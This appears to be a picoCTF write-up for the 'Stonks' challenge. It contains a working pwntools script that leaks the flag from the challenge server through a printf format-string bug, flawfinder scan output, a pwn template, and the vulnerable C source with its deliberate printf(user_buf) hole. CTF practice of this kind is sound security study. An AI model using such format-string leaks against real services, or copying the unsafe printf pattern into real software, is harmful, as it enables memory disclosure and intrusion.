@@ -1,0 +1,310 @@
+Stonks
+
+printf()  format string attack.
+https://en.wikipedia.org/wiki/Uncontrolled_format_string
+https://owasp.org/www-community/attacks/Format_string_attack
+
+<pre><code>
+$ python3 exploit.py
+from pwn import *
+
+flag = b''
+for i in range(15, 25):
+    with context.local(log_level = "error"):
+        r = remote("mercury.picoctf.net", 20195)
+        r.sendlineafter("What would you like to do?\n", "1")
+        r.sendlineafter("What is your API token?\n", f"%{i}$p")
+        r.recvuntilS("Buying stonks with token:\n")
+        out = r.recvline()
+        try:
+            res = p32(int(out.decode(), 16))
+            flag += res
+        except Exception:
+            pass
+        r.recvall()
+
+print(flag)
+</code></pre>
+kali@kali:~/picoCTF/stonks$ flawfinder vuln.c 
+Flawfinder version 2.0.19, (C) 2001-2019 David A. Wheeler.
+Number of rules (primarily dangerous function names) in C/C++ ruleset: 222
+Examining vuln.c
+
+FINAL RESULTS:
+
+vuln.c:26:  [4] (shell) system:
+  This causes a new program to execute and is difficult to use safely
+  (CWE-78). try using a library call that implements the same functionality
+  if available.
+vuln.c:93:  [4] (format) printf:
+  If format strings can be influenced by an attacker, they can be exploited
+  (CWE-134). Use a constant for the format specification.
+vuln.c:123:  [3] (random) srand:
+  This function is not sufficiently random for security-related functions
+  such as key and nonce creation (CWE-327). Use a more secure technique for
+  acquiring random values.
+vuln.c:11:  [2] (buffer) char:
+  Statically-sized arrays can be improperly restricted, leading to potential
+  overflows or other issues (CWE-119!/CWE-120). Perform bounds checking, use
+  functions that limit length, or ensure that the size is larger than the
+  maximum possible length.
+vuln.c:66:  [2] (buffer) char:
+  Statically-sized arrays can be improperly restricted, leading to potential
+  overflows or other issues (CWE-119!/CWE-120). Perform bounds checking, use
+  functions that limit length, or ensure that the size is larger than the
+  maximum possible length.
+vuln.c:67:  [2] (misc) fopen:
+  Check when opening files - can an attacker redirect it (via symlinks),
+  force the opening of special file type (e.g., device files), move things
+  around to create a race condition, control its ancestors, or change its
+  contents? (CWE-362).
+vuln.c:91:  [1] (buffer) scanf:
+  It's unclear if the %s limit in the format string is small enough
+  (CWE-120). Check that the limit is sufficiently small, or use a different
+  input function.
+
+ANALYSIS SUMMARY:
+
+Hits = 7
+Lines analyzed = 148 in approximately 0.01 seconds (16449 lines/second)
+Physical Source Lines of Code (SLOC) = 122
+Hits@level = [0]  16 [1]   1 [2]   3 [3]   1 [4]   2 [5]   0
+Hits@level+ = [0+]  23 [1+]   7 [2+]   6 [3+]   3 [4+]   2 [5+]   0
+Hits/KSLOC@level+ = [0+] 188.525 [1+] 57.377 [2+] 49.1803 [3+] 24.5902 [4+] 16.3934 [5+]   0
+Minimum risk level = 1
+
+Not every hit is necessarily a security vulnerability.
+You can inhibit a report by adding a comment in this form:
+// flawfinder: ignore
+Make *sure* it's a false positive!
+You can use the option --neverignore to show these.
+
+There may be other security vulnerabilities; review your code!
+See 'Secure Programming HOWTO'
+(https://dwheeler.com/secure-programs) for more information.
+
+kali@kali:~/picoCTF/stonks$ gcc -g -m32 vuln.c -o vul
+
+kali@kali:~/picoCTF/stonks$ pwn template --host mercury.picoctf.net --port 20195 vul
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+# This exploit template was generated via:
+# $ pwn template --host mercury.picoctf.net --port 20195 vul
+from pwn import *
+
+# Set up pwntools for the correct architecture
+exe = context.binary = ELF('vul')
+
+# Many built-in settings can be controlled on the command-line and show up
+# in "args".  For example, to dump all data sent/received, and disable ASLR
+# for all created processes...
+# ./exploit.py DEBUG NOASLR
+# ./exploit.py GDB HOST=example.com PORT=4141
+host = args.HOST or 'mercury.picoctf.net'
+port = int(args.PORT or 20195)
+
+def start_local(argv=[], *a, **kw):
+    '''Execute the target binary locally'''
+    if args.GDB:
+        return gdb.debug([exe.path] + argv, gdbscript=gdbscript, *a, **kw)
+    else:
+        return process([exe.path] + argv, *a, **kw)
+
+def start_remote(argv=[], *a, **kw):
+    '''Connect to the process on the remote host'''
+    io = connect(host, port)
+    if args.GDB:
+        gdb.attach(io, gdbscript=gdbscript)
+    return io
+
+def start(argv=[], *a, **kw):
+    '''Start the exploit against the target.'''
+    if args.LOCAL:
+        return start_local(argv, *a, **kw)
+    else:
+        return start_remote(argv, *a, **kw)
+
+# Specify your GDB script here for debugging
+# GDB will be launched if the exploit is run via e.g.
+# ./exploit.py GDB
+gdbscript = '''
+tbreak main
+continue
+'''.format(**locals())
+
+#===========================================================
+#                    EXPLOIT GOES HERE
+#===========================================================
+# Arch:     i386-32-little
+# RELRO:    Partial RELRO
+# Stack:    No canary found
+# NX:       NX enabled
+# PIE:      PIE enabled
+
+io = start()
+
+# shellcode = asm(shellcraft.sh())
+# payload = fit({
+#     32: 0xdeadbeef,
+#     'iaaa': [1, 2, 'Hello', 3]
+# }, length=128)
+# io.send(payload)
+# flag = io.recv(...)
+# log.success(flag)
+
+io.interactive()
+
+kali@kali:~/picoCTF/stonks$ 
+<pre><code>
+kali@kali:~/picoCTF/stonks$ cat vuln.c 
+#include <stdlib.h>
+#include <stdio.h>
+#include <string.h>
+#include <time.h>
+
+#define FLAG_BUFFER 128
+#define MAX_SYM_LEN 4
+
+typedef struct Stonks {
+        int shares;
+        char symbol[MAX_SYM_LEN + 1];
+        struct Stonks *next;
+} Stonk;
+
+typedef struct Portfolios {
+        int money;
+        Stonk *head;
+} Portfolio;
+
+int view_portfolio(Portfolio *p) {
+        if (!p) {
+                return 1;
+        }
+        printf("\nPortfolio as of ");
+        fflush(stdout);
+        system("date"); // TODO: implement this in C
+        fflush(stdout);
+
+        printf("\n\n");
+        Stonk *head = p->head;
+        if (!head) {
+                printf("You don't own any stonks!\n");
+        }
+        while (head) {
+                printf("%d shares of %s\n", head->shares, head->symbol);
+                head = head->next;
+        }
+        return 0;
+}
+
+Stonk *pick_symbol_with_AI(int shares) {
+        if (shares < 1) {
+                return NULL;
+        }
+        Stonk *stonk = malloc(sizeof(Stonk));
+        stonk->shares = shares;
+
+        int AI_symbol_len = (rand() % MAX_SYM_LEN) + 1;
+        for (int i = 0; i <= MAX_SYM_LEN; i++) {
+                if (i < AI_symbol_len) {
+                        stonk->symbol[i] = 'A' + (rand() % 26);
+                } else {
+                        stonk->symbol[i] = '\0';
+                }
+        }
+
+        stonk->next = NULL;
+
+        return stonk;
+}
+
+int buy_stonks(Portfolio *p) {
+        if (!p) {
+                return 1;
+        }
+        char api_buf[FLAG_BUFFER];
+        FILE *f = fopen("api","r");
+        if (!f) {
+                printf("Flag file not found. Contact an admin.\n");
+                exit(1);
+        }
+        fgets(api_buf, FLAG_BUFFER, f);
+
+        int money = p->money;
+        int shares = 0;
+        Stonk *temp = NULL;
+        printf("Using patented AI algorithms to buy stonks\n");
+        while (money > 0) {
+                shares = (rand() % money) + 1;
+                temp = pick_symbol_with_AI(shares);
+                temp->next = p->head;
+                p->head = temp;
+                money -= shares;
+        }
+        printf("Stonks chosen\n");
+
+        // TODO: Figure out how to read token from file, for now just ask
+
+        char *user_buf = malloc(300 + 1);
+        printf("What is your API token?\n");
+        scanf("%300s", user_buf);
+        printf("Buying stonks with token:\n");
+        printf(user_buf);
+
+        // TODO: Actually use key to interact with API
+
+        view_portfolio(p);
+
+        return 0;
+}
+
+Portfolio *initialize_portfolio() {
+        Portfolio *p = malloc(sizeof(Portfolio));
+        p->money = (rand() % 2018) + 1;
+        p->head = NULL;
+        return p;
+}
+
+void free_portfolio(Portfolio *p) {
+        Stonk *current = p->head;
+        Stonk *next = NULL;
+        while (current) {
+                next = current->next;
+                free(current);
+                current = next;
+        }
+        free(p);
+}
+
+int main(int argc, char *argv[])
+{
+        setbuf(stdout, NULL);
+        srand(time(NULL));
+        Portfolio *p = initialize_portfolio();
+        if (!p) {
+                printf("Memory failure\n");
+                exit(1);
+        }
+
+        int resp = 0;
+
+        printf("Welcome back to the trading app!\n\n");
+        printf("What would you like to do?\n");
+        printf("1) Buy some stonks!\n");
+        printf("2) View my portfolio\n");
+        scanf("%d", &resp);
+
+        if (resp == 1) {
+                buy_stonks(p);
+        } else if (resp == 2) {
+                view_portfolio(p);
+        }
+
+        free_portfolio(p);
+        printf("Goodbye!\n");
+
+        exit(0);
+}
+kali@kali:~/picoCTF/stonks$ 
+
+</code></pre>
